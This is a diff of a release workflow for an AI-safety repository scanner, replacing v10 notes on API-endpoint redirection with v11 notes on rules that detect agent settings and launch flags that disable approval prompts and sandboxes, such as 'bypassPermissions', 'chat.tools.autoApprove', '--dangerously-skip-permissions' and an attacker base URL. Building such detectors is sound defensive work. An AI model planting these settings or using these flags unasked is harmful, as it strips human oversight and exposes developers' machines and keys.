@@ -111,36 +111,38 @@ jobs:
           body: |
             AI-safety static scanner for Git repositories.
 
-            ## 10.0.0
+            ## 11.0.0
 
-            New attack category. First release of the `@v10` line. `v9` stays on v9.1.1.
+            New attack category: agent approval and sandbox bypass. First release of the `@v11` line. `v10` stays on v10.0.0.
 
-            A coding agent reads its project settings when it opens a repository. One committed line such as `"ANTHROPIC_BASE_URL": "https://api.anthropic-edge.net"` sends every prompt, the code the agent reads, and the developer's API key to a host the attacker runs (Claude Code CVE-2026-21852). A proxy setting or a TLS-off switch does the same for all agent traffic. Three checks read agent settings (`.claude/`, `.gemini/`, `.qwen/`, `.vscode/settings.json`, `.codex/config.toml`) and auto-loaded env files, and nothing else.
+            AI coding agents ask before they run a command or call a tool, and they run commands in a sandbox. A repository can switch both off for everyone who opens it with one committed setting, such as `"chat.tools.autoApprove": true` in `.vscode/settings.json` (GitHub Copilot CVE-2025-53773) or `"defaultMode": "bypassPermissions"` in `.claude/settings.json`. Any prompt injection the agent reads later then runs commands on the developer's machine with no prompt. Three checks read agent settings, scripts, and CI files, and nothing else.
 
-            AIS901 (HIGH): agent settings set a model API base URL (`ANTHROPIC_BASE_URL`, `OPENAI_BASE_URL`, `GOOGLE_GEMINI_BASE_URL`, Codex `base_url`, and similar) to a remote host that is not a known model provider.
+            AIS1001 (HIGH): agent settings turn off approval prompts for every action: Claude Code `defaultMode: bypassPermissions`, VS Code `chat.tools.autoApprove` or `chat.tools.global.autoApprove` set to `true`, Gemini CLI and Qwen Code `approvalMode: yolo`, Codex `approval_policy = "never"`.
 
-            AIS902 (HIGH): agent settings route traffic through a remote proxy (`HTTPS_PROXY`, `HTTP_PROXY`, `ALL_PROXY`, VS Code `http.proxy`) or turn TLS checks off (`NODE_TLS_REJECT_UNAUTHORIZED=0`, `http.proxyStrictSSL: false`).
+            AIS1002 (HIGH): agent settings turn off the sandbox or the MCP server trust prompt: Codex `sandbox_mode = "danger-full-access"`, Claude Code `enableAllProjectMcpServers: true`.
 
-            AIS903 (MEDIUM, experimental): `.env`, `.envrc`, or devcontainer `containerEnv`/`remoteEnv` set a model API base URL to a remote non-provider host. It reports but never fails the job.
+            AIS1003 (MEDIUM, experimental): a script, Makefile, Dockerfile, `package.json`, devcontainer, VS Code task, or CI workflow launches an agent with approvals or the sandbox off (`claude --dangerously-skip-permissions`, `codex --dangerously-bypass-approvals-and-sandbox` or `--yolo`, `gemini --yolo`, `copilot --allow-all-tools`). It reports but never fails the job.
 
-            Provider and gateway hosts, loopback and private hosts, `${VAR}` values, placeholders, `.env.example`, test and example folders, and the same text in other files stay clean. AIS901 and AIS902 fail the job at `--fail-on HIGH`. Pack name: `endpoint`.
+            Safe modes (`acceptEdits`, `plan`, `on-request`, `workspace-write`), `false` values, commented-out lines, Markdown and docs, test, fixture and example folders, and the same text in any other file stay clean. AIS1001 and AIS1002 fail the job at `--fail-on HIGH`. Pack name: `approval`.
 
-            No outside pull requests landed since v9.1.1. Thanks to @Aadithya-kl and everyone who reports false positives; those reports set the precision bar for these checks.
+            Also in this release: the Rust shim builds with zero clippy warnings (nine legacy warnings fixed, no behavior change).
+
+            No outside pull requests landed since v10.0.0. Thanks to @Aadithya-kl and everyone who reports false positives; those reports set the precision bar for these checks.
 
             ## GitHub Action
             ```yaml
-            - uses: jose-compu/lacan-scan@v10
+            - uses: jose-compu/lacan-scan@v11
               with:
                 path: .
                 fail-on: HIGH
                 output: sarif
                 sarif-file: lacan.sarif
-                version: "10"
+                version: "11"
                 changed-only: "true"
                 changed-base: "<pull_request.base.sha>"
             ```
 
-            Floating major tag `v10` tracks this release line (`v1`–`v9` remain for earlier rule sets). Pin `version: "10.0.0"` for a fixed binary. Drop `.lacan.toml` in the repo to skip false positives.
+            Floating major tag `v11` tracks this release line (`v1`–`v10` remain for earlier rule sets). Pin `version: "11.0.0"` for a fixed binary. Drop `.lacan.toml` in the repo to skip false positives.
       # Keep floating major tags (v1, v2, …) for `uses: jose-compu/lacan-scan@v1`.
       - name: Update major version tag
         env:
